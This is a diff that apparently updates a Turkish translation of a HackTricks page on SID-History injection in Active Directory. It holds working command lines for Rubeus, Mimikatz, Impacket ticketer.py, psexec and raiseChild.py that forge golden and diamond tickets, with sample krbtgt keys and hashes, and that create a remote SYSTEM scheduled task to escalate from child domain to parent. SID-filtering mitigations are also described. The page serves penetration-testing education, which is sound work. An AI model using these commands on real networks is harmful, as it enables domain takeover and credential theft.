@@ -1,34 +1,38 @@
-# SID-History Injection
+# <span class="translation-source-anchor" id="sid-history-injection"></span>SID Geçmişi Enjeksiyonu
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## SID History Injection Attack
+## <span class="translation-source-anchor" id="sid-history-injection-attack"></span>SID Geçmişi Enjeksiyon Saldırısı
 
-**SID History Injection Attack** saldırısının amacı, **kullanıcının eski domaine ait kaynaklara erişmeye devam etmesini sağlarken domainler arasında kullanıcı migration'ına** yardımcı olmaktır. Bu işlem, kullanıcının önceki Security Identifier'ının (SID) yeni hesabının **SID History** değerine **eklenmesiyle** gerçekleştirilir. Dikkat çekici şekilde, parent domain'deki yüksek ayrıcalıklı bir grubun (Enterprise Admins veya Domain Admins gibi) SID'si SID History'ye eklenerek bu işlem yetkisiz erişim sağlamak için manipüle edilebilir. Bu exploitation, parent domain içindeki tüm kaynaklara erişim sağlar.<sup>[[1]](#references)[[2]](#references)</sup>
+**SID Geçmişi Enjeksiyon Saldırısı** , eski etki alanındaki kaynaklara erişimin devamını sağlarken **etki alanları arasında kullanıcı geçişine** yardımcı olmayı amaçlar. Bu, **kullanıcının önceki Güvenlik Tanımlayıcısının (SID) yeni hesabının SID Geçmişine eklenmesiyle** gerçekleştirilir. Özellikle bu süreç, üst etki alanındaki yüksek ayrıcalıklı bir grubun (ör. Enterprise Admins veya Domain Admins) SID'si SID Geçmişine eklenerek yetkisiz erişim sağlamak üzere manipüle edilebilir. Bu istismar, üst etki alanındaki tüm kaynaklara erişim sağlar.<sup>[[1]](#references)[[2]](#references)</sup>
 
-Bu attack'i gerçekleştirmek için iki yöntem vardır: **Golden Ticket** veya **Diamond Ticket** oluşturmak.
+Bu saldırıyı gerçekleştirmek için iki yöntem vardır: **Golden Ticket** veya **Diamond Ticket** oluşturmak.
 
-**"Enterprise Admins"** grubunun SID'sini belirlemek için öncelikle root domain'in SID'sini bulmak gerekir. SID belirlendikten sonra Enterprise Admins grubunun SID'si, root domain'in SID'sine `-519` eklenerek oluşturulabilir. Örneğin root domain SID'si `S-1-5-21-280534878-1496970234-700767426` ise, "Enterprise Admins" grubunun SID'si `S-1-5-21-280534878-1496970234-700767426-519` olur.<sup>[[1]](#references)</sup>
+**"Enterprise Admins"** grubunun SID'sini belirlemek için önce kök etki alanının SID'sini bulmak gerekir. SID belirlendikten sonra, kök etki alanının SID'sinin sonuna `-519` eklenerek Enterprise Admins grubunun SID'si oluşturulabilir. Örneğin, kök etki alanının SID'si `S-1-5-21-280534878-1496970234-700767426` ise, "Enterprise Admins" grubunun ortaya çıkan SID'si `S-1-5-21-280534878-1496970234-700767426-519` olur.<sup>[[1]](#references)</sup>
 
-**Domain Admins** gruplarını da kullanabilirsiniz; bu grupların SID'si **512** ile biter.
+Sonu **512** ile biten **Domain Admins** gruplarını da kullanabilirsiniz.
 
-Başka bir domain'deki bir grubun (örneğin "Domain Admins") SID'sini bulmanın diğer bir yolu:
+Diğer etki alanındaki bir grubun (örneğin "Domain Admins") SID'sini bulmanın başka bir yolu da şudur:
+
 ```bash
 Get-DomainGroup -Identity "Domain Admins" -Domain parent.io -Properties ObjectSid
 ```
+
+
 > [!WARNING]
-> Bir trust relationship içinde SID history'yi devre dışı bırakmanın mümkün olduğunu ve bunun bu saldırının başarısız olmasına neden olacağını unutmayın.
+> Bir güven ilişkisinde SID geçmişinin devre dışı bırakılabileceğini ve bunun bu saldırının başarısız olmasına yol açacağını unutmayın.
 
-[**docs**](https://technet.microsoft.com/library/cc835085.aspx) uyarınca:<sup>[[3]](#references)</sup>
-- netdom tool kullanılarak **forest trust'larında SIDHistory'nin devre dışı bırakılması** (`netdom trust /domain: /EnableSIDHistory:no on the domain controller`)
-- netdom tool kullanılarak **external trust'lara SID Filter Quarantining uygulanması** (`netdom trust /domain: /quarantine:yes on the domain controller`)
-- **Tek bir forest içindeki domain trust'larına SID Filtering uygulanması**, desteklenmeyen bir configuration olduğundan ve breaking changes'e neden olabileceğinden önerilmez. Bir forest içindeki domain güvenilir değilse forest'ın bir üyesi olmamalıdır. Bu durumda öncelikle trusted ve untrusted domain'leri, SID Filtering'in interforest trust'a uygulanabileceği ayrı forest'lara ayırmak gerekir.
+[**Belgelerde**](https://technet.microsoft.com/library/cc835085.aspx) belirtildiği gibi:<sup>[[3]](#references)</sup>
+- netdom aracını kullanarak **orman güvenlerinde SIDHistory'yi devre dışı bırakma** (`netdom trust /domain: /EnableSIDHistory:no on the domain controller`)
+- netdom aracını kullanarak **harici güvenlere SID Filtreleme Karantinası uygulama** (`netdom trust /domain: /quarantine:yes on the domain controller`)
+- Tek bir orman içindeki etki alanı güvenlerine **SID Filtreleme uygulamak** , desteklenmeyen bir yapılandırma olduğundan ve işleyişi bozabilecek değişikliklere yol açabileceğinden önerilmez. Bir ormandaki bir etki alanı güvenilir değilse ormanın üyesi olmamalıdır. Bu durumda, SID Filtrelemenin ormanlar arası bir güven ilişkisine uygulanabilmesi için önce güvenilir ve güvenilmeyen etki alanlarını ayrı ormanlara ayırmak gerekir.
 
-Bunu bypass etme hakkında daha fazla bilgi için şu post'a bakın: [**https://itm8.com/articles/sid-filter-as-security-boundary-between-domains-part-4**](https://itm8.com/articles/sid-filter-as-security-boundary-between-domains-part-4)<sup>[[4]](#references)</sup>
+Bu yöntemi atlatma hakkında daha fazla bilgi için bu gönderiye bakın: [**https://itm8.com/articles/sid-filter-as-security-boundary-between-domains-part-4**](https://itm8.com/articles/sid-filter-as-security-boundary-between-domains-part-4)<sup>[[4]](#references)</sup>
 
-### Diamond Ticket (Rubeus + KRBTGT-AES256)
+### <span class="translation-source-anchor" id="diamond-ticket-rubeus--krbtgt-aes256"></span>Elmas Bilet (Rubeus + KRBTGT-AES256)
 
-Bunu son denediğimde **`/ldap`** arg'ını eklemem gerekti.
+Bunu en son denediğimde **`/ldap`** bağımsız değişkenini eklemem gerekti.
+
 ```bash
 # Use the /sids param
 Rubeus.exe diamond /tgtdeleg /ticketuser:Administrator /ticketuserid:500 /groups:512 /sids:S-1-5-21-378720957-2217973887-3501892633-512 /krbkey:390b2fdb13cc820d73ecf2dadddd4c9d76425d4c2156b89ac551efb9d591a8aa /nowrap /ldap
@@ -44,7 +48,9 @@ execute-assembly ../SharpCollection/Rubeus.exe golden /user:Administrator /domai
 
 # You can use "Administrator" as username or any other string
 ```
-### Golden Ticket (Mimikatz) ile KRBTGT-AES256
+
+### <span class="translation-source-anchor" id="golden-ticket-mimikatz-with-krbtgt-aes256"></span>KRBTGT-AES256 ile Golden Ticket (Mimikatz)
+
 ```bash
 mimikatz.exe "kerberos::golden /user:Administrator /domain:<current_domain> /sid:<current_domain_sid> /sids:<victim_domain_sid_of_group> /aes256:<krbtgt_aes256> /startoffset:-10 /endin:600 /renewmax:10080 /ticket:ticket.kirbi" "exit"
 
@@ -61,7 +67,8 @@ mimikatz.exe "kerberos::golden /user:Administrator /domain:<current_domain> /sid
 # The previous command will generate a file called ticket.kirbi
 # Just loading you can perform a dcsync attack agains the domain
 ```
-golden tickets hakkında daha fazla bilgi için bkz.:
+
+Golden Ticket'lar hakkında daha fazla bilgi için şuraya bakın:
 
 
 {{#ref}}
@@ -69,18 +76,21 @@ golden-ticket.md
 {{#endref}}
 
 
-diamond tickets hakkında daha fazla bilgi için bkz.:
+Elmas biletler hakkında daha fazla bilgi için:
 
 
 {{#ref}}
 diamond-ticket.md
 {{#endref}}
+
 ```bash
 .\asktgs.exe C:\AD\Tools\kekeo_old\trust_tkt.kirbi CIFS/mcorp-dc.moneycorp.local
 .\kirbikator.exe lsa .\CIFS.mcorpdc.moneycorp.local.kirbi
 ls \\mcorp-dc.moneycorp.local\c$
 ```
-Ele geçirilmiş domain'in KRBTGT hash'ini kullanarak root veya Enterprise admin DA'ya yükselin:
+
+Ele geçirilmiş etki alanının KRBTGT karmasını kullanarak kök etki alanının DA'sına veya Kurumsal yöneticisine ayrıcalık yükseltin:
+
 ```bash
 Invoke-Mimikatz -Command '"kerberos::golden /user:Administrator /domain:dollarcorp.moneycorp.local /sid:S-1-5-211874506631-3219952063-538504511 /sids:S-1-5-21-280534878-1496970234700767426-519 /krbtgt:ff46a9d8bd66c6efd77603da26796f35 /ticket:C:\AD\Tools\krbtgt_tkt.kirbi"'
 
@@ -92,16 +102,18 @@ schtasks /create /S mcorp-dc.moneycorp.local /SC Weekely /RU "NT Authority\SYSTE
 
 schtasks /Run /S mcorp-dc.moneycorp.local /TN "STCheck114"
 ```
-Saldırıdan elde edilen izinlerle yeni etki alanında örneğin bir DCSync saldırısı gerçekleştirebilirsiniz:
+
+Saldırıdan elde edilen izinlerle yeni etki alanında, örneğin bir DCSync saldırısı gerçekleştirebilirsiniz:
 
 
 {{#ref}}
 dcsync.md
 {{#endref}}
 
-### Linux'tan
+### <span class="translation-source-anchor" id="from-linux"></span>Linux'tan
 
-#### [ticketer.py](https://github.com/SecureAuthCorp/impacket/blob/master/examples/ticketer.py) ile manuel olarak
+#### <span class="translation-source-anchor" id="manual-with-ticketerpy"></span>[ticketer.py](https://github.com/SecureAuthCorp/impacket/blob/master/examples/ticketer.py) ile manuel
+
 ```bash
 # This is for an attack from child to root domain
 # Get child domain SID
@@ -121,29 +133,33 @@ export KRB5CCNAME=hacker.ccache
 # psexec in domain controller of root
 psexec.py <child_domain>/Administrator@dc.root.local -k -no-pass -target-ip 10.10.10.10
 ```
-#### [raiseChild.py](https://github.com/SecureAuthCorp/impacket/blob/master/examples/raiseChild.py) kullanılarak otomatik
 
-Bu, **child domain'den parent domain'e ayrıcalık yükseltmeyi otomatikleştiren** bir Impacket script'idir. Script şunlara ihtiyaç duyar:
+#### <span class="translation-source-anchor" id="automatic-using-raisechildpy"></span>[raiseChild.py](https://github.com/SecureAuthCorp/impacket/blob/master/examples/raiseChild.py) kullanarak otomatik
 
-- Hedef domain controller
-- Child domain'de bir admin kullanıcısına ait kimlik bilgileri
+Bu, **alt etki alanından üst etki alanına ayrıcalık yükseltmeyi otomatikleştiren** bir Impacket betiğidir. Betiğin gereksinimleri:
 
-Akış şu şekildedir:
+- Hedef etki alanı denetleyicisi
+- Alt etki alanında yönetici kullanıcısının kimlik bilgileri
 
-- Parent domain'deki Enterprise Admins grubunun SID'sini alır
-- Child domain'deki KRBTGT hesabının hash'ini alır
-- Bir Golden Ticket oluşturur
-- Parent domain'e giriş yapar
-- Parent domain'deki Administrator hesabının kimlik bilgilerini alır
-- `target-exec` switch'i belirtilirse, Psexec aracılığıyla parent domain'in Domain Controller'ına authenticate olur.
+İşleyiş şu şekildedir:
+
+- Üst etki alanındaki Kurumsal Yöneticiler grubunun SID'sini alır
+- Alt etki alanındaki KRBTGT hesabının karmasını alır
+- Golden Ticket oluşturur
+- Üst etki alanında oturum açar
+- Üst etki alanındaki Administrator hesabının kimlik bilgilerini alır
+- `target-exec` anahtarı belirtilirse Psexec üzerinden üst etki alanının Etki Alanı Denetleyicisi'nde kimlik doğrulaması yapar.
+
 ```bash
 raiseChild.py -target-exec 10.10.10.10 <child_domain>/username
 ```
-## Referanslar
 
-- [1] [Sneaky Active Directory Persistence #14: SID History - adsecurity.org](https://adsecurity.org/?p=1772)
-- [2] [Security Identifier (SID) nedir? - SentinelOne](https://www.sentinelone.com/blog/windows-sid-history-injection-exposure-blog/)
-- [3] [Trustler için Güvenlik Hususları - Microsoft TechNet](https://technet.microsoft.com/library/cc835085.aspx)
-- [4] [itm8.com - Etki Alanları Arasında Güvenlik Sınırı Olarak SID Filter, 4. Bölüm](https://itm8.com/articles/sid-filter-as-security-boundary-between-domains-part-4)
+## <span class="translation-source-anchor" id="references"></span>Kaynaklar
+
+- [1] [Gizli Active Directory Kalıcılığı #14: SID Geçmişi - adsecurity.org](https://adsecurity.org/?p=1772)
+- [2] [Güvenlik Tanımlayıcısı (SID) Nedir? - SentinelOne](https://www.sentinelone.com/blog/windows-sid-history-injection-exposure-blog/)
+- [3] [Güven İlişkilerine Yönelik Güvenlik Hususları - Microsoft TechNet](https://technet.microsoft.com/library/cc835085.aspx)
+- [4] [itm8.com - Etki Alanları Arasında Güvenlik Sınırı Olarak SID Filtreleme, Bölüm 4](https://itm8.com/articles/sid-filter-as-security-boundary-between-domains-part-4)
 
 {{#include ../../banners/hacktricks-training.md}}
+
